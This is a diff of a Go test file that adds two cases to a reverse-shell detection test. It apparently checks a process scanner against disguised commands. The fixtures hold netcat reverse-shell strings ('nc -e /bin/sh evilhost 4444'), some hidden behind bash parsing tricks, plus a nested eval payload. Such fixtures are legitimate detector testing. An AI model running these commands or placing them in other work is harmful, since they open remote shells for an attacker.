@@ -352,6 +352,8 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "nc -e after a # behind a line continuation", processes: []Process{{PID: 1, User: "1000", Command: "sh -c echo a\\\n#b; nc -e /bin/sh evilhost 4444", Name: "sh"}}, wantCount: 1},
 		{name: "nc -e after a shift in $[ ]", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo $[1<<2]\nnc -e /bin/sh evilhost 4444", Name: "bash"}}, wantCount: 1},
 		{name: "nc -e after << in a parameter expansion", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo ${x:-<<E}\nnc -e /bin/sh evilhost 4444", Name: "bash"}}, wantCount: 1},
+		{name: "nc -e after a shift in an array subscript", processes: []Process{{PID: 1, User: "1000", Command: "bash -c a[1<<2]=3\nnc -e /bin/sh evilhost 4444", Name: "bash"}}, wantCount: 1},
+		{name: "nc -e after a shift in an array literal", processes: []Process{{PID: 1, User: "1000", Command: "bash -c arr=([1<<2]=x)\nnc -e /bin/sh evilhost 4444", Name: "bash"}}, wantCount: 1},
 		{name: "nc -e in dash nested subshells", processes: []Process{{PID: 1, User: "1000", Command: "sh -c ((nc -e /bin/sh evilhost 4444))", Name: "sh"}}, wantCount: 1},
 		{name: "nc -e in a substitution inside arithmetic", processes: []Process{{PID: 1, User: "1000", Command: "bash -c echo $(( $(nc -e /bin/sh evilhost 4444) + 1 ))", Name: "bash"}}, wantCount: 1},
 		{name: "deeply nested shell payloads", processes: []Process{{PID: 1, User: "1000", Command: `sh -c eval eval eval eval eval 'echo bash -i'`, Name: "sh"}}, wantCount: 1},
